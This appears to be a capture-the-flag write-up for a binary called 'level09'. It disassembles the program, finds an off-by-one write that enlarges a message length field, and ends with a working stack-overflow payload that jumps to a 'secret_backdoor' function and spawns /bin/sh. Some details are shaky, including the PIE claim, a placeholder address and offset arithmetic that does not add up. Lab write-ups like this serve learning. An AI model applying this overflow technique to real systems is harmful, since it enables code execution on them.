@@ -1,0 +1,244 @@
+
+## first run:
+
+i run the ./level09 :
+
+```bash
+./level09 
+--------------------------------------------
+|   ~Welcome to l33t-m$n ~    v1337        |
+--------------------------------------------
+>: Enter your username
+>>: admin
+>: Welcome, admin
+>: Msg @Unix-Dude
+>>: 1337
+>: Msg sent!
+```
+
+the program ask for username and msg,
+
+i start dissameling elf file:
+
+## functions:
+
+using "echo 'info functions' | gdb -q level09"
+i found :
+
+```asm
+    0x000055555555488c  secret_backdoor
+    0x00005555555548c0  handle_msg
+    0x0000555555554932  set_msg
+    0x00005555555549cd  set_username
+    0x0000555555554aa8  main
+```
+
+## secret_backdoor:
+    1 The function runs fgets, waiting for input, and saves it into the local buffer.
+    2 The function then runs system(buffer)
+
+## main:
+    the main function only do:
+
+    ```asm
+    0x0000000000000aac <+4>:	lea    0x15d(%rip),%rdi        # 0xc10
+    0x0000000000000ab3 <+11>:	callq  0x730 <puts@plt>
+    0x0000000000000ab8 <+16>:	callq  0x8c0 <handle_msg>
+    ```
+
+    ```c
+        puts("--------------------------------------------\n"
+            "|   ~Welcome to l33t-m$n ~    v1337        |\n"
+            "--------------------------------------------");
+            
+        handle_msg();
+    ```
+
+    but there is something werid the address look deferent , that because the exec file compiled with NO PIE mode
+
+## handle_msg:
+
+    reserve 192 bytes local vars
+    and set 0 to 5 bytes of momory
+
+    ```asm
+        movq   $0x0,(%rax)
+        movq   $0x0,0x8(%rax)
+        movq   $0x0,0x10(%rax)
+        movq   $0x0,0x18(%rax)
+        movq   $0x0,0x20(%rax)
+    ```
+
+    equivalent to:
+
+    ```c
+        memset(var, 0, 40);
+    ```
+
+    and then call set_username(var);
+
+    ```asm
+        lea    -0xc0(%rbp),%rax
+        mov    %rax,%rdi
+        callq  0x9cd <set_username>
+    ```
+
+    and call set_msg(var) with the sam parram
+
+
+## set_username:
+
+    Initialization & Buffer Clearing
+
+    ```asm
+        sub    $0xa0,%rsp                 ; Allocate stack space
+        mov    %rdi,-0x98(%rbp)           ; Save structure pointer parameter
+        lea    -0x90(%rbp),%rax           ; Destination = local_buffer
+        mov    $0x0,%eax                  ; Fill value = 0
+        mov    $0x10,%rcx                 ; Count = 16 quadwords (16 * 8 = 128 bytes)
+        rep stos %rax,%es:(%rdi)          ; Fast inline zero-fill loop
+    ```
+
+    ```c
+        char local_buffer[128]; 
+        memset(local_buffer, 0, 128);
+    ```
+
+    Prompting and Getting User Input
+
+    ```asm
+        lea    0x1e1(%rip),%rdi           ; Load pointer to string constant
+        callq  0x730 <puts@plt>           ; Print string
+        ...
+        mov    $0x80,%esi                 ; Limit = 128 bytes (0x80)
+        lea    -0x90(%rbp),%rax           ; Target = local_buffer
+        mov    %rax,%rdi                  ; 1st argument for fgets
+        callq  0x770 <fgets@plt>          ; Read stdin into local_buffer
+    ```
+
+    ```c
+        puts(">: Enter your username");
+        printf(">>: ");
+        fgets(local_buffer, 128, stdin);
+    ```
+
+    Copying local_buffer to msg_struct->username Loop
+
+    ```asm
+        movl   $0x0,-0x4(%rbp)           
+        jmp    0xa6a                   
+
+        movzbl -0x90(%rbp,%rax,1),%ecx 
+        mov    -0x98(%rbp),%rdx         
+        mov    %cl,0x8c(%rdx,%rax,1)
+        addl   $0x1,-0x4(%rbp)
+
+        cmpl   $0x28,-0x4(%rbp)
+        jg     0xa81
+    ```
+
+    ```c
+        for (int i = 0; i <= 40; i++) {
+            if (local_buffer[i] == '\0') break;
+            msg_struct->username[i] = local_buffer[i];
+        }
+    ```
+
+    so: 
+    set_username clears a 128-byte local stack buffer,
+    reads up to 128 bytes of user input into it via fgets,
+    and then executes a loop that copies that data byte-by-byte into the structure's username field
+
+## handle_msg:
+
+    Before jumping into set_msg, the program sets up the structural pointer argument inside %rdi, just like it did for set_username.
+
+    and set_msg Prompting the User
+
+    ```asm
+        lea    0x295(%rip),%rdi           ; Load string pointer (">: Msg @Unix-Dude")
+        callq  0x730 <puts@plt>           ; Print the prompt to stdout
+    ```
+
+    ```c
+        puts(">: Msg @Unix-Dude");
+        printf(">>: ");
+    ```
+
+    Reading and Bounded Copying
+
+    ```asm
+        sub    $0x410,%rsp         
+        ...
+        mov    $0x400,%esi             
+        callq  0x770 <fgets@plt>       
+
+        mov    -0x98(%rbp),%rax
+        movslq 0xb4(%rax),%rdx
+
+        mov    %rax,%rdi                 
+        lea    -0x400(%rbp),%rsi        
+        callq  0xXXX <strncpy@plt>        
+    ```
+
+    ```c
+        char local_msg_buffer[1024];
+        if (fgets(local_msg_buffer, 1024, stdin) != NULL) {
+            strncpy(msg_struct->message, local_msg_buffer, msg_struct->max_msg_len);
+        }
+    ```
+
+    The function reads a large block of text from stdin into a temporary scratch buffer on its own stack frame,
+    and then copies it using a length restriction read directly out of your structure
+
+
+i can now see the loop constraint allows 41 iterations,
+index 40 writes directly past the 40 byte boundary of the username array.
+This index lands squarely on top of the msg_struct->max_msg_len integer.
+
++-----------------------------------------------------------+
+|               Saved Return Address (RET)                  |  <- Highest Address
+| (Points back to main() -- Target for Control Redirection) |
++-----------------------------------------------------------+
+|                Saved Frame Pointer (RBP)                  |
+|               (Previous Function's RBP)                   |
++-----------------------------------------------------------+
+|                   Alignment Padding                       |
+|                   (Compiler Padding)                      |
++-----------------------------------------------------------+
+|                     msg.max_msg_len                       |  <- Integer boundary field
+|           (Overwritten by the off-by-one loop)            |
++-----------------------------------------------------------+
+|                                                           |
+|                     msg.username                          |  <- 40 Bytes
+|                 (Index 40 spills out)                     |
+|                                                           |
++-----------------------------------------------------------+
+|                                                           |
+|                                                           |
+|                     msg.message                           |  <- 140 Bytes
+|              (Source of cascading copy)                   |
+|                                                           |
+|                                                           |
++-----------------------------------------------------------+  <- Lowest Address (RSP)
+
+so The normal limit value of max_msg_len is overwritten by whatever character byte
+sat at position 40 in your input string (for example, a byte value like \xff or 255).
+
+The Message Input (Second Prompt)
+
+Because that length tracker was artificially expanded during Phase set_username,
+the copying function is told it can legally copy way more data than the message buffer can physically hold (for example copying 255 bytes into a 140-byte buffer)
+
+so the payload will be :
+
+```bash
+    username    : "A" * 40 + "\xff"(1 bytes to override max_msg_len) + "\n"
+    msg         : "A" * (140 + 40 + 4 + 8 + 8) + "0x000055555555488c" + "/bin/sh"
+```
+
+finally:
+
+```bash
+(python -c 'print("A" * 40 + "\xff" + "\n" + "A" * 200 + "\x8c\x48\x55\x55\x55\x55\x00\x00" + "\n" + "/bin/sh")'; cat) | ./level09
+```
